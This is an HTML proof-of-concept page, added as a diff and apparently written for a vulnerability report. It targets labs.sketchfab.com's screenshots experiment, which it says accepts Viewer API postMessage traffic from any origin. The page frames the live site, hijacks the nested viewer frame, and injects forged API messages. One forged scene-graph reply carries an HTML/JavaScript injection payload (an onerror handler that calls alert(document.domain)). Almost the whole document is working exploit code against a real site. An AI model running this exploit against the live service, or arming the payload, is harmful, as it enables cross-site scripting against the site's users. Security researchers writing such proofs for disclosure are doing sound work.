@@ -1,0 +1,36 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>i8756 labs screenshots PoC</title>
+<body style="margin:0;font:14px monospace">
+<script>
+// Demonstrates: labs.sketchfab.com/experiments/screenshots trusts Viewer API messages from any origin (test page, own public model).
+var UID='e3c3072cab4b4ef2ba8bc796f588d1ef';
+if (window.top!==window) {
+  // role: listener document placed in the nested viewer frame
+  var node={type:'"><img src=x onerror="if(!window.q){q=1;alert(document.domain)}"><i x="',instanceID:1,name:'n',children:[]};
+  var fired=false;
+  window.top.postMessage({log:'listener loaded'},'*');
+  addEventListener('message',function(e){
+    if(e.source!==window.parent||!e.data||!e.data.type)return;
+    window.top.postMessage({log:'recv from '+e.origin+': '+JSON.stringify(e.data)},'*');
+    if(e.data.type!=='api.request')return;
+    if(e.data.member==='getSceneGraph'){
+      window.parent.postMessage({type:'api.request.result',instanceId:e.data.instanceId,requestId:e.data.requestId,results:[null,node]},'*');
+      window.top.postMessage({log:'sent forged scene graph',won:1},'*');
+    } else if(!fired){
+      fired=true;
+      window.parent.postMessage({type:'api.event',instanceId:e.data.instanceId,results:['viewerready']},'*');
+      window.top.postMessage({log:'id leaked, sent forged viewerready',leak:1},'*');
+    }
+  });
+} else {
+  var p=new URLSearchParams(location.search), t0=performance.now();
+  document.body.innerHTML='<pre id=l style="height:200px;overflow:auto;margin:0;background:#eee"></pre><iframe id=f style="width:1200px;height:800px;border:0"></iframe>';
+  var L=document.getElementById('l'), f=document.getElementById('f');
+  window.log=function(s){L.textContent+=((performance.now()-t0)/1000).toFixed(2)+' '+s+'\n';L.scrollTop=1e6};
+  addEventListener('message',function(e){ if(e.data&&e.data.log){log(e.data.log); if(e.data.leak)window.leaked=1;} });
+  window.swap=function(){log('swap nested frame');f.contentWindow.frames[0].location=location.href.split('?')[0]+'?listen'};
+  window.reinit=function(n){log('reinit '+n);f.src='https://labs.sketchfab.com/experiments/screenshots/#model/'+UID+'?n='+n};
+  reinit(0);
+  if(p.get('swap'))setTimeout(swap,+p.get('swap'));
+}
+</script>
